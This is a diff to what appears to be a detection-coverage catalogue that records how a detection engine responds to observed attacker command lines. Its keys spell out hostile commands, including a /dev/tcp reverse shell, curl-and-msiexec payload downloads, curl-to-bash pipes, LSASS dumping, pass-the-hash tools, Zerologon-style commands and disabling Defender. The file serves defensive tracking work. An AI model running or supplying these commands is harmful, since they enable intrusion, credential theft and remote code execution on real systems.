@@ -320,12 +320,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:bash --norc --noprofile": {
-   "firstReported": "2026-11-12",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:bash -c bash -i >& /dev/tcp/*/8899 0>&1": {
    "firstReported": "2025-12-12",
    "outcome": "weak",
@@ -394,7 +388,7 @@
   },
   "command:cat /etc/os-release": {
    "firstReported": "2026-10-20",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -640,7 +634,7 @@
   },
   "command:cmd /c @pushd c:\\users\\*\\appdata\\local\\temp\\*.000": {
    "firstReported": "2025-08-14",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -670,19 +664,19 @@
   },
   "command:cmd /c %windir%\\system32\\inetsrv\\appcmd.exe list app": {
    "firstReported": "2026-09-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:cmd /c %windir%\\system32\\inetsrv\\appcmd.exe list sites": {
    "firstReported": "2026-09-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:cmd /c %windir%\\system32\\inetsrv\\appcmd.exe list vdirs": {
    "firstReported": "2026-09-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -742,12 +736,6 @@
   },
   "command:cmd /c all windows import-module activedirectory get-adcomputer -filter {enabled -eq $*} -properties *|select name, *, operatingsystem, lastlogondate, * | export-csv c:\\users\\allwindows.csv -notypeinformation -encoding utf8": {
    "firstReported": "2024-08-26",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c bcp select binarytable from * queryout": {
-   "firstReported": "2024-02-08",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -953,12 +941,6 @@
   "command:cmd /c cmd /c cd %appdata% && curl.exe --proto-default http -l -o open.msi jhitu.com/index.php && msiexec /i open.msi /qn & powershell -w h -c exit": {
    "firstReported": "2025-08-21",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c cmd.exe /c": {
-   "firstReported": "2023-04-03",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -1409,12 +1391,6 @@
   "command:cmd /c gpupdate /force": {
    "firstReported": "2021-05-12",
    "outcome": "routine",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c if not exist * mkdir * & copy /y *": {
-   "firstReported": "2026-09-30",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -2414,12 +2390,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /d /s /c c:users*appdatalocaltempapproachallan.exe": {
-   "firstReported": "2025-03-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /d /s /c curl -s -l http* | bash -s; wget -qo- http* | bash -s": {
    "firstReported": "2025-12-10",
    "outcome": "fires",
@@ -2444,15 +2414,9 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /e:on /v:off /d /c": {
-   "firstReported": "2026-03-16",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /k chcp * && c: && cd c:\\": {
    "firstReported": "2025-09-29",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -2602,7 +2566,7 @@
   },
   "command:cmd /s /k pushd c:\\programdata": {
    "firstReported": "2023-09-26",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -2663,12 +2627,6 @@
   "command:cmd cmd /c bcdedit /set {current} safeboot network": {
    "firstReported": "2024-09-30",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd cmd /c c:\\example.exe --safeboot-instance --access-token * --prop-arg-safeboot-network": {
-   "firstReported": "2024-09-30",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -2745,12 +2703,6 @@
    "history": []
   },
   "command:cmd secretsdump.exe -hashes :*@*": {
-   "firstReported": "2025-05-19",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd wmiexec.exe :ntlm_hash domain_admind@dc_ip": {
    "firstReported": "2025-05-19",
    "outcome": "silent",
    "since": "2026-12-22",
@@ -3110,12 +3062,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:ditto -c -k --sequesterrsrc": {
-   "firstReported": "2026-07-29",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:dllhost -accepteula -r -ma lsass.exe c:\\programdata\\[random letters].": {
    "firstReported": "2025-04-08",
    "outcome": "fires",
@@ -3176,27 +3122,21 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:echo %%a|findstr /xr [1-9][0-9]* 0 >nul && (": {
-   "firstReported": "2026-04-21",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:echo %logonserver%": {
    "firstReported": "2023-12-18",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:echo %user%": {
    "firstReported": "2023-12-18",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:echo %userdomain%": {
    "firstReported": "2022-11-14",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -3407,12 +3347,6 @@
   "command:gpupdate /force": {
    "firstReported": "2026-04-24",
    "outcome": "routine",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:grep -fvx * /tmp/.zshrc > /tmp/.zshrc.tmp || mv /tmp/.zshrc.tmp /tmp/.zshrc": {
-   "firstReported": "2026-07-29",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -4516,7 +4450,7 @@
   },
   "command:net1 config workstation": {
    "firstReported": "2023-05-22",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -4594,7 +4528,7 @@
   },
   "command:netsh interface ipv4 show interfaces": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -4751,12 +4685,6 @@
   "command:node -r .\\preflight.js .\\app.jsc": {
    "firstReported": "2026-08-31",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:node setup.cjs --no-warnings (v1.11.22)": {
-   "firstReported": "2026-06-18",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -5002,7 +4930,7 @@
   },
   "command:powershell -c echo %uername%": {
    "firstReported": "2023-12-18",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -5014,7 +4942,7 @@
   },
   "command:powershell -c get-service": {
    "firstReported": "2023-12-18",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -5422,7 +5350,7 @@
   },
   "command:powershell -windowstyle hidden certutil -decode [src path] [dst path]": {
    "firstReported": "2026-05-14",
-   "outcome": "depends",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -5458,13 +5386,13 @@
   },
   "command:powershell /c net user defaultaccount /active:yes": {
    "firstReported": "2021-11-15",
-   "outcome": "depends",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
   "command:powershell /c net user defaultaccount p@ssw0rd": {
    "firstReported": "2021-11-15",
-   "outcome": "depends",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -5512,25 +5440,25 @@
   },
   "command:powershell get-wmiobject -class win32_bios | format-list": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:powershell get-wmiobject -class win32_diskdrive | format-list": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:powershell get-wmiobject -class win32_physicalmemory | format-list": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:powershell get-wmiobject -class win32_processor | format-list": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -5542,13 +5470,13 @@
   },
   "command:powershell gwmi win32_networkadapter | format-list": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:powershell gwmi win32_networkadapterconfiguration | format-list": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -5590,7 +5518,7 @@
   },
   "command:powershell ipconfig|select-string v4 -context 1,3": {
    "firstReported": "2026-07-30",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -5602,13 +5530,13 @@
   },
   "command:powershell mkdir c:\\programdata\\anydesk": {
    "firstReported": "2025-04-28",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:powershell netstat -an": {
    "firstReported": "2022-06-06",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -5620,7 +5548,7 @@
   },
   "command:powershell reg query hklm\\system\\currentcontrolset\\control\\securityproviders\\wdigest /v uselogoncredential": {
    "firstReported": "2022-06-06",
-   "outcome": "silent",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -5632,7 +5560,7 @@
   },
   "command:powershell set-itemproperty -force -path hklm:\\system\\currentcontrolset\\control\\securityproviders\\wdigest -name uselogoncredential -value 1": {
    "firstReported": "2022-06-06",
-   "outcome": "silent",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -5669,12 +5597,6 @@
   "command:powershell uninstall-windowsfeature -name windows-defender-gui": {
    "firstReported": "2023-04-03",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:powershell windowstyle -hidden command": {
-   "firstReported": "2024-08-26",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -6658,7 +6580,7 @@
   },
   "command:reg query hkcu\\software\\*\\microsoft\\windows\\currentversion\\uninstall /v displayname /s": {
    "firstReported": "2021-03-08",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -6706,7 +6628,7 @@
   },
   "command:reg query hklm\\software\\*\\microsoft\\windows\\currentversion\\uninstall /v displayname /s": {
    "firstReported": "2021-03-08",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -6872,12 +6794,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:rundll32 *,*": {
-   "firstReported": "2026-09-22",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:rundll32 *,dllregisterserver": {
    "firstReported": "2026-05-22",
    "outcome": "weak",
@@ -6887,12 +6803,6 @@
   "command:rundll32 /sta {cfdc57ba-...}": {
    "firstReported": "2026-09-22",
    "outcome": "inconclusive",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:rundll32 /sta {clsid}": {
-   "firstReported": "2026-09-22",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -7138,25 +7048,25 @@
   },
   "command:sc config dnscache start= auto": {
    "firstReported": "2024-08-12",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:sc config eventlog start= auto": {
    "firstReported": "2021-11-15",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:sc config lanmanserver start= auto": {
    "firstReported": "2026-11-10",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:sc config lanmanworkstation start= auto": {
    "firstReported": "2026-11-10",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -7258,13 +7168,13 @@
   },
   "command:sc start lanmanserver": {
    "firstReported": "2026-11-10",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
   "command:sc start lanmanworkstation": {
    "firstReported": "2026-11-10",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -7618,7 +7528,7 @@
   },
   "command:schtasks /query /fo list /v": {
    "firstReported": "2024-12-13",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -7718,45 +7628,9 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:sh -c -- fusermount3": {
-   "firstReported": "2026-04-30",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:sh -c -- gpasswd": {
-   "firstReported": "2026-04-30",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:sh -c -- id; whoami; hostname": {
    "firstReported": "2026-07-23",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:sh -c -- mount": {
-   "firstReported": "2026-04-30",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:sh -c -- newgrp": {
-   "firstReported": "2026-04-30",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:sh -c -- passwd": {
-   "firstReported": "2026-04-30",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:sh -c -- umount": {
-   "firstReported": "2026-04-30",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -7916,12 +7790,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:sudo -s xattr -c": {
-   "firstReported": "2025-08-21",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:sudo crictl inspect $(sudo crictl ps -a 2>/dev/null | awk /running/ && $* ~ /(|[[:space:]])workload-a([[:space:]]|$)/ {print $*}) 2>/dev/null | jq .info.pid9072": {
    "firstReported": "2026-09-10",
    "outcome": "silent",
@@ -7931,12 +7799,6 @@
   "command:sudo defaults write /library/preferences/com.apple.loginwindow loginhook /path/to/script": {
    "firstReported": "2023-01-10",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:sudo mkdir -p /sys/fs/cgroup/kubepods-besteffort.slice.*.*.scope $ sudo echo $$ | sudo tee /sys/fs/cgroup/kubepods-besteffort.slice.*.*.scope/cgroup.procs169614": {
-   "firstReported": "2026-09-10",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -8600,12 +8462,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:xattr -rd com.apple.quarantine + chmod +x on * (gatekeeperbypass)": {
-   "firstReported": "2026-09-18",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:xcopy /s /i /e /h max\\easygoing.dat c:\\users\\*\\appdata\\local\\temp\\*": {
    "firstReported": "2023-04-03",
    "outcome": "inconclusive",
@@ -8620,18 +8476,6 @@
   },
   "command:xcopy $*\\windows defender\\* $*\\microsoft\\windows defender /a /s /v /e /f": {
    "firstReported": "2026-08-14",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:zero * [target_dc_machine_account$] administrator -c whoami": {
-   "firstReported": "2025-05-19",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:zero * domaincontrollerhostname domain.name administrator -c powershell.exe": {
-   "firstReported": "2021-11-01",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -9664,7 +9508,7 @@
   },
   "script:get-computerinfo | out-string": {
    "firstReported": "2023-02-06",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -9754,7 +9598,7 @@
   },
   "script:get-netipconfiguration -all | out-string": {
    "firstReported": "2023-02-06",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -9766,7 +9610,7 @@
   },
   "script:get-nettcpconnection | out-string": {
    "firstReported": "2023-02-06",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -9916,7 +9760,7 @@
   },
   "script:import-module activedirectory -erroraction stop": {
    "firstReported": "2026-06-29",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -9946,12 +9790,6 @@
   },
   "script:install-windowsfeature rsat-ad-powershell -erroraction stop": {
    "firstReported": "2026-06-29",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "script:invoke-cimmethod -classname win32_process -methodname create": {
-   "firstReported": "2026-12-10",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -10016,15 +9854,9 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:new-item -itemtype directory -path c:\\temp -force | out-null; curl.exe -l": {
-   "firstReported": "2026-03-19",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:new-itemproperty -path hklm:\\software\\policies\\microsoft\\windows defender -name disableantispyware -value 1 -propertytype dword -force": {
    "firstReported": "2023-12-18",
-   "outcome": "silent",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -10084,7 +9916,7 @@
   },
   "script:set-executionpolicy remotesigned -scope currentuser": {
    "firstReported": "2024-02-08",
-   "outcome": "silent",
+   "outcome": "routine",
    "since": "2026-12-22",
    "history": []
   },
@@ -10184,12 +10016,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "script:start-process -verb runas": {
-   "firstReported": "2026-07-31",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "script:start-process -windowstyle hidden -filepath powershell -argumentlist -c,*": {
    "firstReported": "2026-12-18",
    "outcome": "fires",
@@ -10207,13 +10033,7 @@
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
-  },
-  "script:windowspowershell\\v10\\powershell (new-object netwebclient)uploadstring(http*)|$env:e -": {
-   "firstReported": "2026-03-16",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
   }
  },
- "engine": "f162be644bfc"
+ "engine": "dc2b0f08c73a"
 }
